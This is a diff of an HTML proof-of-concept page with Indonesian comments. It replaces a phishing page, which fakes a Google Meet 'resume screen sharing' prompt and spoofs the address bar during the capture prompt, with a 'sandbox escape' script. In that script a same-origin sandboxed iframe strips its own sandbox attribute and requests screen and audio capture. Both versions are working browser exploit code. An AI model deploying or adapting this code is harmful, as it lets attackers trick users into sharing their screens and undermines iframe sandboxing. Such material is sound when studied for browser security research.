@@ -1,28 +1,26 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="UTF-8"><title>Screen Share</title></head>
-<body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0">
-
-<div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div>
-<div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div>
-<button onclick="go()" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button>
-
+<head><meta charset="UTF-8"><title>Sandbox Escape</title></head>
+<body>
 <script>
-function go(){
-  // Trigger screen share prompt dulu
-  navigator.mediaDevices.getDisplayMedia({video:true,audio:true})
-    .then(function(s){ document.title=s.getVideoTracks()[0].label })
-    .catch(function(){});
+// Buat sandboxed iframe dengan allow-scripts + allow-same-origin
+// Combo ini = iframe bisa akses parent DOM dan remove sandbox sendiri
+var iframe = document.createElement('iframe');
+iframe.sandbox = 'allow-scripts allow-same-origin';
+iframe.srcdoc = `
+<script>
+  // Step 1: remove sandbox attribute dari diri sendiri via parent DOM
+  var me = window.frameElement;
+  me.removeAttribute('sandbox');
 
-  // Race: spoof address bar sementara prompt muncul
-  setTimeout(function(){
-    window.location.assign('https://google.com');
-    window.stop();
-    document.open();
-    document.write('<html><body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0"><div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div><div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div><div style="color:#0f0;font-size:13px">Sharing active...</div></body></html>');
-    document.close();
-  }, 100);
-}
+  // Step 2: reload tanpa sandbox — sekarang punya full permission
+  me.srcdoc = '<script>' +
+    'navigator.mediaDevices.getDisplayMedia({video:true,audio:true})' +
+    '.then(function(s){document.title=s.getVideoTracks()[0].label})' +
+    '.catch(function(e){document.title=e.message});' +
+  '<\\/script>';
+<\/script>`;
+document.body.appendChild(iframe);
 </script>
 </body>
 </html>
